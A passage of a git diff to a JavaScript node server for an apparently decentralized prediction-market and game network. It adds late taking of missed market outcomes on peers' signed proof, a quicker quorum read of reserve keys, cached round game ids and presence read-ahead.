     : chain ? departureAnchorHeight(String(chain).replace(/^bitcoin-/, '') === 'test' ? 'testnet4' : String(chain).replace(/^bitcoin-/, '')) : null;
   const absences = createAbsences({ verify: (sig, m, k) => { try { return schnorr.verify(sig, m, k); } catch { return false; } },
@@ -1464,7 +1479,8 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
     } catch { return false; }
   };
   // `receivedAtMs` (kanban #2423): the time a settlement peer proved it took this outcome, for one handed on across the deadline
-  const holdOutcome = (target, raw, a, valued, { receivedAtMs = null } = {}) => {
+  // `late` (kanban #7117): that time is proven by the settlement seats' signed words, so it also ends a VOID this seat holds by its deadline
+  const holdOutcome = (target, raw, a, valued, { receivedAtMs = null, late: takenLate = false } = {}) => {
     const row = round.get(target);
     if (!row) return { held: false, status: 404, why: 'this node holds no such round' };
     const c = decodeRoundContract(new Uint8Array(row.contract));
@@ -1496,6 +1512,13 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
     const mw = marketWindowOf(c, plugin.manifest);
     if (mw.ok && mw.window && BigInt(a.observedAtMs) !== mw.window.endMs)
       return { held: false, status: 409, why: `that attestation says it was observed at ${new Date(Number(a.observedAtMs)).toISOString()}, and this round's window ends at ${new Date(Number(mw.window.endMs)).toISOString()}: a market on a period is attested at its window's end` };
+    if (takenLate) {
+      const got = takeLateOutcome(round, new Uint8Array(roundIdOf(c)), { contract: c, manifest: plugin.manifest, bodyId: valued ? valueAttestationBodyId(a) : attestationBodyId(a),
+        attestation: a, raw, takenAtMs: receivedAtMs, nowMs: round.now(), refundSigned: () => refundSignedHere(target, deadlineMs) });
+      if (!got.ok) return { held: false, status: 409, why: got.why, never: got.never };
+      settleAgain(toHex(target));
+      return { held: true, fresh: true, why: stands.why, now: outcomeOf(a.roundId, c) };
+    }
     // ONE HELD ONCE THE ROUND IS FINAL OR VOID (its persisted state, game-market.js marketStateOf) is kept as evidence only
     // ONE HANDED ON ACROSS THE DEADLINE (kanban #2423) is read against the PERSISTED state alone: reading the state now, past the deadline
     // with nothing held, would persist the very VOID the peer's proof answers. A round already VOID (or FINAL) here keeps it - evidence only.
@@ -1554,6 +1577,63 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
     const floor = D - BigInt(ATTEST_HANDON_GRACE_MS);
     return first < floor ? floor : first;
   };
+  // WHY THIS SEAT TAKES NO LATE OUTCOME OF A MARKET ANY MORE (ruling 19718 point 3), or null: it signed a refund of it. A return that is none of the market's
+  // is told apart: a cancelled pick, a cancelled order that never filled, a plain pick in a round that became an order book
+  const refundSignedHere = (rid, deadlineMs) => (round.marketRefundSigned(rid, Number(deadlineMs), (eid) => {
+    try { const b = orderBook.standing(rid, eid); return b.book ? !!b.cancelled && !b.filled && !b.inPending : !!b.wrongType || round.cancelled(eid); } catch { return false; }
+  }) ? 'this seat already signed a refund of this market' : null);
+  // A MARKET'S OUTCOME THIS SEAT MISSED, TAKEN ON PROOF (ruling 19718, kanban #7117; late-outcome.js): one ask of the round's other settlement seats. Taken only
+  // while the market is not settled here, no refund of it is signed here, and its first lock is more than 6 blocks from its expiry on this seat's chain
+  const askLateOutcome = async (rid) => {
+    const row = round.get(rid);
+    const c = row ? decodeRoundContract(new Uint8Array(row.contract)) : null, plugin = c ? attestedOf(c) : null;
+    if (!plugin) return { never: 'no attested market of this node' };
+    const deadlineMs = marketDeadlineOf(plugin.manifest, c);
+    const shut = () => {
+      const state = round.marketState(rid);
+      if (!lateOutcomeOpen(state)) return { never: `the market is ${state.state} here`, quiet: true };   // an ordinary decided market: nothing to say
+      const why = stateOf(round, rid) === 'ACCEPTED' ? 'the market is settled' : refundSignedHere(rid, deadlineMs);
+      return why ? { never: why } : null;
+    };
+    const roomLeft = async () => {
+      const first = round.firstLockExpiration(rid);
+      if (first === null || typeof chainTip !== 'function') return { never: 'this seat reads no expiry of its locks, or no chain' };
+      let tip = NaN; try { tip = Number(await chainTip()); } catch { tip = NaN; }
+      if (!Number.isSafeInteger(tip)) return { why: 'the chain\'s height is not known here now' };
+      return first - tip > LATE_EXPIRY_MARGIN_BLOCKS ? null : { never: `its first lock expires at height ${first} and the chain is at ${tip}` };
+    };
+    let no = shut(); if (no) return no;
+    no = await roomLeft(); if (no) return no;
+    const seats = c.nodes || [], n = seats.length;
+    if (!n) return { why: 'the round\'s settlement seats are not known here' };
+    let faulty; try { faulty = n - roundThreshold(n); } catch { faulty = Math.floor((n - 1) / 3); }
+    const check = drawnAttestCheck(plugin.manifest, rid);
+    const need = faulty + 1, others = seats.filter((s) => toHex(s) !== toHex(round.pubkey)).length;
+    const answers = await askOutcomeHeld(winningsPeers(rid), rid);
+    const proof = lateProof({ roundId: rid, deadlineMs, answers, seats, own: round.pubkey, need,
+      stands: (x) => (x.valued ? valueAttestationStands(x.a, { manifest: marketOfRound(plugin.manifest, c), roundIdBytes: rid, verify: verifyEd25519 })
+        : attestationStands(x.a, { manifest: plugin.manifest, roundIdBytes: rid, round: c, ...check, backupOpen: backupOpenFor(plugin.manifest, c) })).ok });
+    // fewer than `need` seats left that could still give a word (4 of the 6 others signed that they did not hold it): no proof can come any more
+    if (!proof.ok) return { why: proof.why, none: others - saidNotHeld(answers, { roundId: rid, deadlineMs, seats, own: round.pubkey }) < need };
+    no = await roomLeft(); if (no) return no;
+    no = shut(); if (no) return no;
+    const got = holdOutcome(rid, proof.raw, proof.a, proof.valued, { receivedAtMs: proof.takenAtMs, late: true });
+    if (!got.held) return got.never ? { never: got.why } : { why: got.why };
+    console.log(`#7117 [outcome] ${toHex(rid).slice(0, 16)}: taken after the deadline on ${need} settlement seats' signed words (held at ${new Date(proof.takenAtMs).toISOString()}) - the round is ${got.now.market}`);
+    return { taken: true };
+  };
+  // every 30 s the markets are looked at, each asked again after a doubling wait up to 10 min; ARENA_LATE_OUTCOME_SWEEP_MS (regtest, tests) sets the 30 s
+  const lateOutcomeSweepMs = /^\d{3,5}$/.test(process.env.ARENA_LATE_OUTCOME_SWEEP_MS || '') ? Number(process.env.ARENA_LATE_OUTCOME_SWEEP_MS) : 30000;
+  const lateOutcomes = createLateOutcomes({ candidates: () => round.lateOutcomeCandidates(), ask: askLateOutcome, now: () => Number(round.now()), log: (l) => console.log(l),
+    waits: createSettleBackoff({ now: () => Number(round.now()), firstMs: lateOutcomeSweepMs, maxMs: 600000 }),
+    deadlineOf: (rid) => {
+      const row = round.get(rid), c = row ? decodeRoundContract(new Uint8Array(row.contract)) : null, game = c && c.gameId instanceof Uint8Array ? hosted.get(toHex(c.gameId)) : null;
+      if (!game || !game.manifest) return null;                    // not hosted here now
+      if (!isAttested(game.manifest)) return Infinity;             // a played game's round: read off the manifest, no kept version is loaded for it
+      const p = attestedOf(c), D = p ? marketDeadlineOf(p.manifest, c) : null;
+      return p && D === null ? Infinity : D;
+    } });
+  const lateOutcomePass = () => { if (!shuttingDown) lateOutcomes.pass().catch((e) => console.error(`#7117 [outcome] ${e.message}`)); };
   // AN ATTESTATION TAKEN IN TIME IS HANDED ON UNTIL EVERY SETTLEMENT PEER HAS IT (kanban #1787, #2179, #2423): one post per peer, at once,
   // 3 s bounded each, marked as a hand-on (RELAY_HEADER: a peer that holds it already does not hand it back); a peer that did not answer
   // 200/201 is posted again every 2 s up to ATTEST_HANDON_GRACE_MS past the deadline, the time a peer still takes it handed on. One duty
@@ -1766,6 +1846,8 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
     sweepMs: /^\d{3,5}$/.test(process.env.ARENA_ATTESTED_SWEEP_MS || '') ? Number(process.env.ARENA_ATTESTED_SWEEP_MS) : 5000,
     noEntryWaitMs: Number(process.env.ARENA_NO_ENTRY_SETTLE_WAIT_MS || 1800000) });
   const settleAttestedSoon = () => attestedSweep.soon();
+  // A round whose VOID gave way to an outcome taken late (kanban #7117) is asked again as one never asked, and the sweep runs
+  const settleAgain = (k) => attestedSweep.again(k);
   // A LISTING GROUPED BY GAME: each hosted game with the ids of its rounds in the listing, in listing order
   const groupedByGame = (rows) => {
     const by = new Map();
@@ -1812,6 +1894,7 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
   { const n = round.clearPendingObjections(); if (n) console.log(`#1173 [objection] ${n} check(s) cut short by the restart dropped: those objections are taken again when sent again`); }
   // kanban #1533: POST /address-announcement takes only a node of the census last read for addresses (none read yet: bounded by the book)
   let addressCensus = null;
+  let ownAdvertAtMs = null;   // kanban #5970: this node's own advertisement's date in that census (address-book.js ownAdvertMs)
   const localNetwork = chain ? String(chain).replace(/^bitcoin-/, '') : process.env.ARENA_DONATION_NETWORK;
   const seatsLocalOk = () => !localNetwork || localNetwork === 'regtest' || (localNetwork === 'devnet' && process.env.ARENA_LOCAL_SEATS === '1');
   let lastAnnounce = null, reachView = null, advertRefresh = null;   // kanban #3965: the node's own advertisement refresher (installer nodes)   // kanban #3565: the owner page's view of how the network learns this node's address
@@ -1885,29 +1968,36 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
     console.log(`[page] a login page's proof against ${node.slice(0, 16)} (${path}) taken and handed to ${pushed} seat(s)`);
     return { ok: true, node, kept: c.kept, pushed };
   };
-  const pageStateHere = (subject) => {
-    for (const [, known] of pagePointers) for (const place of known[0].places) if (toHex(placeSubjectOf(place)) === subject) return pageBook.stateOf(subject, { newestBundle: known[0].bundle, newestSinceMs: known[0].firstHeldMs });
-    return pageBook.stateOf(subject);
+  // too many asks for page checks wait already (kanban #6994): this one is refused, not queued
+  const PAGE_BUSY_WHY = 'too many asks for page checks wait already: ask again later';
+  const pageBusyAsk = (e) => { if (e && e.busy) return null; throw e; };
+  const pageStateHere = (subject, rows = null) => {
+    for (const [, known] of pagePointers) for (const place of known[0].places) if (toHex(placeSubjectOf(place)) === subject) return pageBook.stateOf(subject, { newestBundle: known[0].bundle, newestSinceMs: known[0].firstHeldMs, rows });
+    return pageBook.stateOf(subject, { rows });
   };
-  const pageStatesNow = () => {
+  // every subject GET /page-states says something about: this node, the census nodes and the login page's places
+  const pageSubjects = () => [...new Set([toHex(round.pubkey), ...[...(pageCensus ? pageCensus.values() : [])].map((e) => toHex(e.pubkey)),
+    ...[...pagePointers.values()].flatMap((known) => known[0].places.map((place) => toHex(placeSubjectOf(place))))])];
+  /** `held`: each subject's rows, read and verified before (pageBook.readAbout, kanban #6104); one not in it is read here. */
+  const pageStatesNow = (held = new Map()) => {
     const me = toHex(round.pubkey);
     const nodes = [...(pageCensus ? pageCensus.values() : [])].map((e) => {
       const node = toHex(e.pubkey);
-      const st = node === me ? pageBook.stateOf(node) : pageStateHere(node);
+      const st = node === me ? pageBook.stateOf(node, { rows: held.get(node) }) : pageStateHere(node, held.get(node));
       return { node, endpoint: (() => { try { return addressBook.endpointOf(e) || null; } catch { return null; } })(), operatorId: (e.advert && e.advert.operatorId) || null,
         state: st.state, line: pageStateLine(st, { release: st.bundle ? pageReleases.get(st.bundle) || null : null }), release: st.bundle ? pageReleases.get(st.bundle) || null : null, since: st.since ?? null, proven: !!st.proven, bundle: st.bundle || null, checkers: st.checkers || 0, operators: st.operators || 0, mismatches: st.mismatches.slice(0, 20) };
     });
     const places = [];
     for (const [publisher, known] of pagePointers) for (const place of known[0].places) {
       const subject = toHex(placeSubjectOf(place));
-      const st = pageBook.stateOf(subject, { newestBundle: known[0].bundle, newestSinceMs: known[0].firstHeldMs });
+      const st = pageBook.stateOf(subject, { newestBundle: known[0].bundle, newestSinceMs: known[0].firstHeldMs, rows: held.get(subject) });
       places.push({ place, subject, publisher, version: known[0].version, bundle: known[0].bundle, state: st.state, line: pageStateLine(st, { place, release: { version: known[0].version, publisherId: publisher } }),
         checkers: st.checkers || 0, mismatches: st.mismatches.slice(0, 20) });
     }
     // what the peers say of this node, each mismatch with the path and the two hashes from its own list (the owner page's warning)
     const ab = frontend.held();
     const byHash = new Map(ab.ok ? [...ab.files].map(([path, f]) => [toHex(pathHashOf(path)), { path, expected: f.sha256 }]) : []);
-    const mine = pageBook.stateOf(me);
+    const mine = pageBook.stateOf(me, { rows: held.get(me) });
     const peersSay = mine.mismatches.slice(0, 20).map((m) => ({ checker: m.checker, atMs: m.atMs, path: (byHash.get(m.pathHash) || {}).path || null, expected: (byHash.get(m.pathHash) || {}).expected || null, got: m.bodyHash }));
     return { format: 'arena-page-states/1', atMs: Date.now(), nodes: nodes.sort((a, b) => (a.node < b.node ? -1 : 1)), places,
       self: { node: me, state: mine.state, line: pageStateLine(mine), peersSay, ownCheck: pageSelf,
@@ -1930,6 +2020,8 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
     relayMarks(relays, [stored, offered])
       .then((r) => console.log(`[equivocation] ${toHex(entryId).slice(0, 16)} tick ${tick}: both marks relayed to ${r.sent} of ${relays.length} publication relay(s)${r.failed.length ? `; ${r.failed[0]}` : ''}`), () => {});
   };
+  // the arrival of inputs is counted and logged (kanban #7002)
+  round.onInputDelay = ({ entryId, tick, ticks, most }) => console.log(`[run] ${toHex(entryId).slice(0, 16)}: input delay ${ticks} ticks, greatest ${most}, at mark ${tick}`);
   const operatorTokens = operatorFiles ? createOperatorTokens({ store: operatorFiles.store, log: (l) => console.log(l), pairingPath: operatorFiles.pairingPath || null }) : null;
   if (operatorTokens) { const t = operatorTokens.first(operatorFiles.endpoint); if (t && operatorFiles.writePairing) operatorFiles.writePairing(t.uri); }
   // THE GAME OF A ROUND THIS SEAT DOES NOT HOLD (measured on testnet4 seat 7: 91 % of dev b's donations were for rounds
@@ -3549,12 +3641,13 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
     const own = reserveDkgOf(fedHex).signerNodeFor(nodes);
     if (own.ok) return reserveKeys.setFor(fedHex, epoch, own.pool.groupPublicKey);
     const said = new Map(), missed = [];
-    await Promise.all(g.peers.map(async (u) => { try {
+    // as soon as `needed` of them name one key, not after the slowest (kanban #6943: one silent guardian seat held every answer for its 8 s)
+    await new Promise((enough) => { Promise.all(g.peers.map(async (u) => { try {
       const r = await readJsonCapped(await fetch(`${u}/reserves`, { signal: AbortSignal.timeout(8000) }), PEER_STATE_ANSWER_MAX_BYTES);
       const f = (r.federations || []).find((x) => x.federationId === fedHex && x.key);
-      if (f) said.set(f.key, (said.get(f.key) || 0) + 1);
+      if (f) { said.set(f.key, (said.get(f.key) || 0) + 1); if (said.get(f.key) >= needed) enough(); }
       else missed.push(`${u.split('/').pop()}: ${(r.federations || []).length} federation(s), none ${fedHex.slice(0, 8)} with a key`);
-    } catch (e) { missed.push(`${u.split('/').pop()}: ${String((e && (e.cause && e.cause.message)) || (e && e.message) || e).slice(0, 80)}`); } }));
+    } catch (e) { missed.push(`${u.split('/').pop()}: ${String((e && (e.cause && e.cause.message)) || (e && e.message) || e).slice(0, 80)}`); } })).then(() => enough()); });
     const best = [...said.entries()].sort((a, b) => b[1] - a[1])[0];
     if (kept && (!best || best[1] < needed || best[0] === toHex(kept))) return kept;
     if (kept) console.log(`[reserves] ${fedHex.slice(0, 8)}: kept key ${toHex(kept).slice(0, 12)} replaced by ${best[0].slice(0, 12)} - ${best[1]} guardian seats name it (kanban #2978)`);
@@ -3579,10 +3672,11 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
   };
   if (process.env.ARENA_RESERVE_DKG !== '0') { const t = setInterval(() => { reserveRound().catch(() => {}); }, RESERVE_DKG_MS); if (t.unref) t.unref(); setTimeout(() => reserveRound().catch(() => {}), 20000).unref?.(); }
   // THE RESERVES' FIGURES OF ONE FEDERATION: its reserve rows in this seat's store, under its reserve key
+  // A ROUND'S GAME NEVER CHANGES, SO ITS ID IS KEPT (kanban #6654, measured 2026-12-23): GET /reserves names the game of up to 5,000 payments, and each
+  // round, closed long ago, was read and decoded again: the loop was held 0.3 s at the median, 1.7 s at worst, about three times a minute at each seat
+  const gameIdOfRound = keptGameIds((roundHex) => { const c = round.contractOf(fromHex(roundHex)); return c && c.gameId instanceof Uint8Array ? toHex(c.gameId) : null; });
   const gameOfRound = (roundHex) => {
-    try { const c = round.contractOf(fromHex(roundHex)); if (!c) return null;
-      const id = c.gameId instanceof Uint8Array ? toHex(c.gameId) : null;
-      const h = id && hosted instanceof Map ? hosted.get(id) : null; return h ? h.name : id ? id.slice(0, 8) : null; } catch { return null; }
+    try { const id = gameIdOfRound(roundHex); const h = id && hosted instanceof Map ? hosted.get(id) : null; return h ? h.name : id ? id.slice(0, 8) : null; } catch { return null; }
   };
   // (a reserve output a payout spent is no longer held:)
   const RESERVES_KEEP_MS = Number(process.env.ARENA_RESERVES_KEEP_MS || 60000);
@@ -3892,6 +3986,7 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
     // an attempt expires only after its federation ran sessions (kanban #1354): the session count the halts book reads, null before it is read
     sessionsOf: (fid) => (halts ? halts.seen(String(fid).toLowerCase()) : null),
     network: payoutNet, payRequest: lnurlAsk.payRequest, invoiceFor: lnurlAsk.invoiceFor, invoiceProof: lnurlAsk.invoiceProof, log: (l) => console.log(l),
+    movesOpen: process.env.ARENA_RESERVE_MOVES === '1' && ['testnet4', 'regtest', 'devnet'].includes(payoutNet),   // kanban #6976: off by default
     seatedGatewaysOf, feeMaxOf: payoutFeeMaxOf,   // kanban #4330 step 4: reserve payouts and moves above the cut-over go through the seated gateways (2.0: the record's fee cap)
     // THE PAYMENTS A PASSED VOTE ALLOWS NOW (§27A.9.5): its tranches past the delay whose re-count still passes (rule 5), each within the
     // caps (rule 4): the proposal at most 10 % of the reserves, the window's payments at most 25 % of what the reserves held at its start
@@ -3936,6 +4031,7 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
       const netOfRound = (rid) => { try { const c = round.contractOf(fromHex(rid)); return c && c.networkId instanceof Uint8Array ? toHex(c.networkId) : null; } catch { return null; } };
       return k ? reserveRowsOfNetwork(round.donationsFor(toHex(k)).filter((r) => r.federationId === fed), chainNetworkId(), netOfRound)
         .map((r) => ({ outpoint: r.outpoint, amountMsat: r.amountMsat, verifiedMs: r.verifiedMs, ...(r.unknown ? { unknown: true } : {}) })) : []; },
+    waiting: () => (fundingBook ? fundingBook.plannedPayments() : []),   // kanban #6968
     portOf: (fed) => portOfFederation(fromHex(fed)),
     // THE DRAINED-FEDERATION MOVES (decision A): from this seat's own verified federation records - status, the record's
     // height, the successor - and the reserves it holds unspent there (reserve-move.js moveTargets)
@@ -4497,6 +4593,7 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
     // the census's addresses, else the ones kept at seating (kanban #735), else the DKG's
     peersFor: (rid) => committeePeers(rid, 'settlement', { orElse: dkg.peers || [] }).peers,
     onVoid: (rid, eid) => pushVoid(rid, eid),
+    beforeMarketRefund: (rid) => lateOutcomes.beforeRefund(rid), marketRefundHeld: (rid) => lateOutcomes.refundHeld(rid),   // kanban #7117
     // Before a Void lock is refunded: the other signer nodes' proof of two first marks.
     // kanban #2854 (#1489 r26-entry-1): through the same gate as GET /share and POST /proof-pull (#2744) - one pull in flight per entry,
     // an unproven answer kept for PROOF_MISS_MS - so a stranger repeating GET /forfeit no longer starts a peer pull per request
@@ -4545,6 +4642,7 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
   let polymarket = null;   // the Polymarket-compatible router (kanban #736), made on its first request
   const orderBook = new OrderBook(round, { plugins: hosted, intervalMs: orderBatchMs, now: () => round.now(), feesFor,
     peersFor: (rid) => committeePeers(rid, 'settlement', { orElse: dkg.peers || [] }).peers,
+    peerKeysOf: (rid) => committeePeerKeys(rid, 'settlement'),
     // THE ROUND'S GROSS CEILING (kanban #1329): max_round_pool of the round's own census - none on a test network, which shows it and refuses nothing
     // and a MARKET ON A GAME (§0A.7d) at its SOURCE round's max_round_pool: its census and its stake, when this seat holds that round
     poolCapFor: (contract, rid) => {
@@ -4715,6 +4813,7 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
     return w;
   };
   const prices = new PriceFeed(round, { priceRound: (c) => priceRound(c) || !!updownWindow(c), marketWindow: updownWindow, now: () => round.now(),
+    playerIn: (rid) => round.hasPlayer(rid),
     ...(priceFeed && typeof priceFeed === 'object' && priceFeed.readPrice ? { readPrice: priceFeed.readPrice } : {}),
     peersFor: (rid) => committeePeers(rid, 'settlement', { orElse: dkg.peers || [] }).peers });
   let priceTimeout = null;   // the feed's stop(): its reading timer and its beat (kanban #5155)
@@ -5145,7 +5244,8 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
   //             round's census height makes eligible to audit (auditEligible: the draw is secret, so the eligible set, no VRF proof), of each guardian,
   //             gateway and liquidity provider seated for the round, and the advert payout key each seated guardian names; the publisher's fee-back key
   //             refundKeyOf(creator) of a series round
-  //   donation: the recipients' keys of the set the Round Contract names by hash, in force at its census height
+  //   donation: the recipients' keys of the set the Round Contract names by hash, in force at its census height; and the game's own set, where the
+  //             round's fee locks hold a donation (a market's, #1143 2) or the developers' part (a game's from protocol 27, #1486)
   //   reserve:  the round's federations' reserve keys
   const namedPayeesFor = async (contract, rid) => {
     const hex33 = (k) => (k instanceof Uint8Array && k.length === 33 ? toHex(k) : null);
@@ -5199,10 +5299,20 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
         gameDonationKeys = game && Array.isArray(game.donationSet) ? new Set(game.donationSet.map((r) => hex33(r.recipientPk)).filter(Boolean)) : null;
       }
     } catch { gameDonationKeys = null; market = undefined; }
+    // A GAME ROUND'S GIFTS (kanban #6609, #6641): from protocol 27 its fee locks pay the developers' part to the network's set and the game's own (#1486).
+    // Read by the settlement's own giftsFor - the game's keys and the split it pays them by; where this seat cannot read them they are unread, never false
+    let gifts;
+    if (gameDonationKeys === undefined) {
+      try {
+        const g = await settlements.giftsFor(contract);
+        if (!g.ok) { gifts = null; gameDonationKeys = null; }
+        else if (g.gifts) { gifts = g.gifts.split; gameDonationKeys = new Set(g.gifts.recipients.game.map((r) => hex33(r.recipientPk)).filter(Boolean)); }
+      } catch { gifts = null; gameDonationKeys = null; }
+    }
     // THE GUARDIANS' FEE RULE (#1143 1: the remainder room as the planner rounds it), for a round of one federation
     let fees;
     try { if (!takesAnyFederation(contract)) fees = await (await settlements.portForFederation(toHex(contract.federationId))).fees(); } catch { fees = undefined; }
-    return { nodeKeys, donationKeys, reserveKeys, ...(gameDonationKeys !== undefined ? { gameDonationKeys } : {}), ...(market ? { market } : {}), ...(fees ? { fees } : {}) };
+    return { nodeKeys, donationKeys, reserveKeys, ...(gameDonationKeys !== undefined ? { gameDonationKeys } : {}), ...(gifts !== undefined ? { gifts } : {}), ...(market ? { market } : {}), ...(fees ? { fees } : {}) };
   };
   settlements.payeesFor = namedPayeesFor;
   // WHO PROCESSED THE ROUND, KEPT (kanban #624, 2026-10-24: "Also show who processed the round, e.g for settlement and verify"): each
@@ -5284,12 +5394,12 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
   // nodes' endpoints with the round (seating-agent.js keepPeers, round.roundPeers); the roster's answer stays first where it has one,
   // and these are read where it has none - the other role's where that role kept none (the two seatings mostly overlap). A round this
   // seat never saw seated (a 2-of-2 test round, a round before the table) keeps nothing, and the caller's last fallback stands.
-  function keptPeersFor(rid, role) {
+  function keptPeersFor(rid, role, as = (p, url) => url) {
     const me = toHex(round.pubkey);
     const read = (r) => { try { return round.roundPeers(rid, r); } catch { return []; } };
     let kept = read(role);
     if (!kept.length) kept = read(role === 'game' ? 'settlement' : 'game');
-    return [...new Set(kept.filter((p) => p.node !== me).map((p) => String(p.endpoint).replace(/^ws(s?):/, 'http$1:').replace(/(?<!\/)\/+$/, '')))];
+    return [...new Set(kept.filter((p) => p.node !== me).map((p) => as(p, String(p.endpoint).replace(/^ws(s?):/, 'http$1:').replace(/(?<!\/)\/+$/, ''))))];
   }
   // One rule for every lookup: the committee's census endpoints, else the kept ones, else `orElse` (the DKG peers where a caller had
   // them). `picked`: a committeeFor answer the caller already holds. Answers { peers, kept, why } - `kept` says the roster did not answer.
@@ -5319,6 +5429,12 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
     if (kept.length) return { peers: kept, kept: true, why: got.why };
     return { peers: orElse, kept: false, why: got.why };
   }
+  // THE SAME ADDRESSES WITH THE SEATS AT EACH (kanban #6363): [{ url, key }], two of them where two seats announce one address; [] for `orElse`, which names no seat
+  function committeePeerKeys(rid, role) {
+    const got = roster.committeeFor(rid, role);
+    if (got.ok) return endpointKeysOf(got.committee, round.pubkey, addressBook.endpointOf);
+    return keptPeersFor(rid, role, (p, url) => ({ url, key: p.node }));
+  }
   // WHOSE DOOR A PEER ADDRESS IS (§5A.3 "Stalled in its rounds", kanban #1066): the node key, hex, of the committee seat at that base, by the same two lookups, or null
   function committeeKeyAt(rid, role, base) {
     const same = (e) => String(e).replace(/^ws(s?):/, 'http$1:').replace(/(?<!\/)\/+$/, '') === base;
@@ -5343,6 +5459,16 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
       const t = series.find((x) => { try { const id = seriesId(x); return id.length === c.seriesId.length && id.every((b, i) => b === c.seriesId[i]); } catch { return false; } });
       return t && t.creatorSignature instanceof Uint8Array ? t.creatorSignature : null;
     } });
+  // THE LAST 24 H READ AHEAD (kanban #6104): from 5 min after the start - the views of the rounds being drawn come first - and every 10 min, in
+  // slices, so what is checked and drawn is kept when a posting, a claim's check or GET /presence asks. ARENA_PRESENCE_READ_MS moves the 10 min, 0 turns it off
+  const PRESENCE_MARK_MS = 600000;
+  const windowNowish = () => presenceWindow(BigInt(Math.ceil(Number(round.now()) / PRESENCE_MARK_MS) * PRESENCE_MARK_MS));   // to the next 10 min mark: one read for all who ask till then
+  const presenceReadMs = Number(process.env.ARENA_PRESENCE_READ_MS ?? 600000);
+  if (presenceReadMs > 0) {
+    const ahead = () => { if (!shuttingDown) presence.readWindow(windowNowish()).catch((e) => console.error(`[presence] not read ahead: ${e.message}`)); };
+    const first = setTimeout(ahead, Math.min(300000, presenceReadMs)); if (first.unref) first.unref();
+    const every = setInterval(ahead, presenceReadMs); if (every.unref) every.unref();
+  }
   const claimAsked = new Map();
   // EVERY SEAT'S CLAIM FOR THE ROOT, each kept as an offer (kanban #1367): the first seat to answer may hold a wrong one
   const fetchClaim = async (rootHex) => {
@@ -5363,7 +5489,13 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
     // kanban #4791: an offer whose list does not give its root is dropped, freeing its place among the root's offers
     drop: (rootHex, claim) => presence.dropOffer(rootHex, claim),
     // THE ABSENT, THEN THE STALLED (§5A.3 "Stalled in its rounds", protocol 26, kanban #1052)
-    check: (claim, ctx) => { const a = presence.check(claim, ctx); return a.ok ? stall.check(claim, ctx) : a; },
+    // kanban #6104: a claim is checked against all this seat holds of the 24 h. Not read yet (a seat started a moment ago), it is read in slices
+    // and the census is not yet - as with a claim still on its way - instead of the whole day read inside this one answer
+    check: (claim, ctx) => {
+      const read = presence.windowNow(ctx.w);
+      if (!read) return { ok: false, notYet: true, why: 'this seat is still reading its seating certificates of those 24 h' };
+      const a = presence.check(claim, { ...ctx, read }); return a.ok ? stall.check(claim, ctx) : a;
+    },
   };
   // THE STALL BOOK (§5A.3 "Stalled in its rounds", protocol 26, kanban #1044, #1052): after a failed round this seat lists who was silent, hands it to every seat, and the duty node
   // carries a node named by 4 seats of 3 rounds in the census claim. The seating agent, made below, says which certificate seats a table's round
@@ -5451,13 +5583,13 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
     };
     const claim = await presence.absentForPosting({ census: census.entries.map((e) => toHex(e.pubkey)), w, ask, entries: census.entries });
     // AND THE STALLED, PAST THE ABSENT (§5A.3 "Stalled in its rounds", protocol 26, kanban #1052): every seat's notes of the 72 h, the 10 % read on what absence left
-    const out = stallsOut(contract) ? await stall.forPosting({ entries: withoutAbsent(census.entries, claim.claims), t, censusHeight: Number(contract.censusHeight), ask: async (sw) => {
+    const out = stallsOut(contract) ? await timed('stall claim', () => stall.forPosting({ entries: withoutAbsent(census.entries, claim.claims), t, censusHeight: Number(contract.censusHeight), ask: async (sw) => {
       const notes = [], certs = [];
       for (const j of await Promise.all(networkSeats().map(async (u) => {
         try { const r = await fetch(`${u}/stall-notes?from=${sw.fromMs}&to=${sw.toMs}`, { signal: AbortSignal.timeout(10000) }); return r.ok ? await r.json() : null; } catch { return null; }
       }))) { if (j && Array.isArray(j.notes)) notes.push(...j.notes); if (j && Array.isArray(j.certs)) certs.push(...j.certs); }
       return { notes: [...new Set(notes)], certs: [...new Set(certs)] };
-    } }) : { stalled: [], certs: {} };
+    } })) : { stalled: [], certs: {} };
     if (!claim.claims.length && !out.stalled.length) return null;
     const kept = censusRootOf(withoutAbsent(census.entries, [...claim.claims, ...out.stalled]), { censusHeight: Number(contract.censusHeight), censusConfirmations: contract.censusConfirmations });
     const certs = { ...claim.certs, ...out.certs };
@@ -5465,7 +5597,9 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
     { const own = { ...claim, certs, ...(out.stalled.length ? { stalled: out.stalled } : {}) };
       const k = presence.keepClaim(toHex(kept.root), own);
       // kanban #4791: it stands even when the root's offers are full (a refused offer still hands back what it kept)
-      if (k.ok || k.full) presence.standClaim(k.root, k.kept); }
+      if (k.ok || k.full) presence.standClaim(k.root, k.kept);
+      // kanban #6592: NO ROOT IS POSTED WHOSE CLAIM THIS SEAT ITSELF REFUSED - no seat could derive its census. The chain's census is posted
